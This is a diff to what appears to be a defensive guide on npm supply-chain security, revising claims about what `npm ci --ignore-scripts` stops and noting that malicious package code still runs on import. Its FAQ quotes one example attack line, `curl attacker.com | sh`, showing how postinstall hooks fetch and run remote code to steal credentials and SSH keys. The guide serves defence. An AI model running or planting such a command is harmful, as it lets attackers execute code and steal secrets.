@@ -93,7 +93,7 @@ When a developer runs `npm install malicious-pkg`, npm **immediately executes `s
    - `npm ci` strictly requires an existing, unmodified `package-lock.json`. It deletes `node_modules` and installs exact commit-level integrity hashes. If `package.json` and `package-lock.json` are out of sync, `npm ci` aborts immediately with an error rather than silently upgrading dependencies.
 2. **Disable Lifecycle Scripts (`--ignore-scripts`)**:
    - In automated builds and developer environments, execute: `npm ci --ignore-scripts`
-   - This completely neutralizes malicious `postinstall` malware. Packages requiring native C++ compilation (e.g. `better-sqlite3`, `argon2`) can be compiled individually or deployed via pre-built binaries.
+   - This stops malware in lifecycle scripts such as `postinstall`. It does not stop malicious code in the package itself, which runs when your build, your tests or your application import it. Packages requiring native C++ compilation (e.g. `better-sqlite3`, `argon2`) can be compiled individually or deployed via pre-built binaries.
 
 ---
 
@@ -275,7 +275,7 @@ Standard typosquatting relies on hasty developer typos and obvious names. The XZ
 
 <details><summary>4. Why should production Docker container builds and CI/CD runners always specify `--ignore-scripts`?</summary>
 
-When a package is installed, npm executes any lifecycle hooks defined in `package.json` (`preinstall`, `install`, `postinstall`). Malicious packages use these scripts to execute shell commands (`curl attacker.com | sh`), stealing environment variables, cloud credentials, and SSH keys. Adding `--ignore-scripts` disables all automatic lifecycle script execution during `npm install` or `npm ci`. The build engine unpacks files safely without executing arbitrary third-party code.
+When a package is installed, npm executes any lifecycle hooks defined in `package.json` (`preinstall`, `install`, `postinstall`). Malicious packages use these scripts to execute shell commands (`curl attacker.com | sh`), stealing environment variables, cloud credentials, and SSH keys. Adding `--ignore-scripts` disables all automatic lifecycle script execution during `npm install` or `npm ci`. The installation then unpacks files without running code of the packages. Code of a malicious package still runs later, when the build or the application imports it, so pinning, review and a delay for new versions remain necessary.
 </details>
 
 <details><summary>5. How does Sigstore Trusted Publishing eliminate the risk of compromised developer credentials in package registries?</summary>
